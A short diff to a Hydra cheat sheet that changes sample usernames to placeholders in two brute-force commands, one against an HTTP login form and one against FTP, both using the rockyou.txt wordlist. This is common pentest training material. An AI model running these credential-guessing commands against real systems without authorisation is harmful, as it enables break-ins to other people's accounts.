@@ -2,10 +2,10 @@
 https://github.com/A1vinSmith/Hydra-Cheatsheet
 
 ### http-post-form
-`hydra -l molly -P rockyou.txt $ip http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect" -V`
+`hydra -l name -P rockyou.txt $ip http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect" -V`
 
 ### ftp
-`hydra -t 4 -l dale -P rockyou.txt -vV $ip ftp`
+`hydra -t 4 -l name -P rockyou.txt -vV $ip ftp`
 
 `-t 4` 4 Number of parallel connections per target
 
